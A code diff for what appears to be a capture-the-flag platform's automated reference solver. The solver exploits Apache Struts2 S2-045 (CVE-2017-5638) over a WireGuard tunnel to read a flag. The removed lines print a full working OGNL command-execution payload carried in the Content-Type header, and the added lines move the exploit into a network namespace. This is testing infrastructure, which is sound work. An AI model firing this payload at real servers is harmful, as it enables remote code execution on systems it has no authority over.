@@ -1,47 +1,29 @@
 """Deterministic reference contestant for the L1 Struts2 S2-045 scenario.
 
 This is fixed attack steps, not an API mock: it provisions the package through
-the real contestant endpoints, brings up the real WireGuard tunnel, exploits
-CVE-2017-5638 (S2-045) to read ``/flag``, and submits through the real submit
-endpoint with an assignment-scoped credential. It is the deterministic stand-in
-for ``e2e-allinone``; ``e2e-dsh`` never falls back to it.
+the real contestant endpoints, brings up the real WireGuard tunnel inside a
+dedicated network namespace, exploits CVE-2017-5638 (S2-045) to read ``/flag``,
+and submits through the real submit endpoint with an assignment-scoped
+credential. It is the deterministic stand-in for ``e2e-allinone``; ``e2e-dsh``
+never falls back to it.
 """
 
 from __future__ import annotations
 
-import http.client
-import re
 import subprocess
+import sys
 from pathlib import Path
 
 from ..api import APIClient, HTTPTransport, cookie_opener
+from ..netns import NetworkNamespace
 from ..package import prepare_package
 from ..report import sanitize
+from ..wgconf import rewrite_endpoint
 from .base import SolveContext, SolveResult
 
-# The command output is written straight to the response body by the OGNL
-# expression; ``__CMD__`` is replaced at runtime, and ``.replace`` (not
-# ``.format``) is used because the payload itself contains ``{``/``}`` map
-# literals that must survive untouched.
-S2_045_PAYLOAD = (
-    "%{(#nike='multipart/form-data')."
-    "(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)."
-    "(#_memberAccess?(#_memberAccess=#dm):"
-    "((#container=#context['com.opensymphony.xwork2.ActionContext.container'])."
-    "(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))."
-    "(#ognlUtil.getExcludedPackageNames().clear())."
-    "(#ognlUtil.getExcludedClasses().clear())."
-    "(#context.setMemberAccess(#dm))))."
-    "(#cmd='__CMD__')."
-    "(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win')))."
-    "(#cmds=(#iswin?{'cmd','/c',#cmd}:{'/bin/sh','-c',#cmd}))."
-    "(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true))."
-    "(#process=#p.start())."
-    "(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream()))."
-    "(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
-)
-
-_FLAG = re.compile(r"\b[0-9a-fA-F]{64}\b")
+# The self-contained exploit script run inside the network namespace so the HTTP
+# request traverses the namespace's wg0.
+S2_045_SCRIPT = Path(__file__).resolve().with_name("s2_045.py")
 
 
 def derive_target(wg_conf: str, *, port: int = 8080, host_offset: int = 10) -> tuple[str, int]:
@@ -64,8 +46,9 @@ def derive_target(wg_conf: str, *, port: int = 8080, host_offset: int = 10) -> t
 
 
 class ReferenceContestant:
-    def __init__(self, *, wg_timeout: float = 30.0) -> None:
+    def __init__(self, *, wg_timeout: float = 30.0, netns_factory=NetworkNamespace) -> None:
         self.wg_timeout = wg_timeout
+        self._netns_factory = netns_factory
 
     def solve(self, context: SolveContext) -> SolveResult:
         try:
@@ -76,46 +59,41 @@ class ReferenceContestant:
             )
             return SolveResult(status=status, score=score)
         except Exception as exc:  # noqa: BLE001 - a solve failure is a result, not a crash
-            message = str(exc)
-            if message == "timed out":
-                message = f"target timed out; wireguard diagnostics: {self._wireguard_diagnostics()}"
-            return SolveResult(status="error", error=sanitize(message))
+            return SolveResult(status="error", error=sanitize(str(exc)))
 
     def _exploit(self, wg_conf: Path) -> str:
         target, port = derive_target(wg_conf.read_text(encoding="utf-8"))
-        up = subprocess.run(["wg-quick", "up", str(wg_conf)], check=False, capture_output=True, text=True)
-        if up.returncode != 0:
-            detail = (up.stderr or up.stdout or "wg-quick returned a non-zero status").strip()
-            raise RuntimeError(f"wg-quick up failed: {sanitize(detail)}")
-        try:
-            return self._run_s2_045(target, port)
-        finally:
-            subprocess.run(
-                ["wg-quick", "down", str(wg_conf)], check=False, capture_output=True, text=True
-            )
-
-    def _run_s2_045(self, host: str, port: int) -> str:
-        payload = S2_045_PAYLOAD.replace("__CMD__", "cat /flag")
-        conn = http.client.HTTPConnection(host, port, timeout=self.wg_timeout)
-        try:
-            conn.request("GET", "/", headers={"Content-Type": payload, "User-Agent": "cyberfield-e2e"})
-            resp = conn.getresponse()
-            body = resp.read().decode(errors="replace")
-        except TimeoutError as exc:
-            raise RuntimeError(f"target timed out; wireguard diagnostics: {self._wireguard_diagnostics()}") from exc
-        finally:
-            conn.close()
-        match = _FLAG.search(body)
-        if match is None:
-            raise RuntimeError("S2-045 exploit returned no 64-hex flag")
-        return match.group(0)
+        with self._netns_factory() as ns:
+            rewrite_endpoint(wg_conf, ns.host_ip)
+            up = ns.run(["wg-quick", "up", str(wg_conf)])
+            if up.returncode != 0:
+                detail = (up.stderr or up.stdout or "wg-quick returned a non-zero status").strip()
+                raise RuntimeError(f"wg-quick up failed: {sanitize(detail)}")
+            try:
+                result = ns.run(
+                    [sys.executable, str(S2_045_SCRIPT), target, str(port), str(self.wg_timeout)],
+                    timeout=self.wg_timeout + 10,
+                )
+                if result.returncode != 0:
+                    detail = (result.stderr or result.stdout or "exploit returned a non-zero status").strip()
+                    raise RuntimeError(
+                        f"S2-045 exploit failed: {sanitize(detail)}; "
+                        f"wireguard diagnostics: {self._wireguard_diagnostics(ns)}"
+                    )
+                return result.stdout.strip()
+            except subprocess.TimeoutExpired as exc:
+                raise RuntimeError(
+                    f"target timed out; wireguard diagnostics: {self._wireguard_diagnostics(ns)}"
+                ) from exc
+            finally:
+                ns.run(["wg-quick", "down", str(wg_conf)])
 
     @staticmethod
-    def _wireguard_diagnostics() -> str:
+    def _wireguard_diagnostics(ns) -> str:
         commands = (["wg", "show"], ["ip", "route", "show", "table", "51820"], ["ip", "rule", "show"])
         parts: list[str] = []
         for command in commands:
-            result = subprocess.run(command, capture_output=True, text=True, check=False)
+            result = ns.run(command)
             parts.append(f"{' '.join(command)}={result.stdout.strip() or result.stderr.strip()}")
         return " | ".join(parts)
 
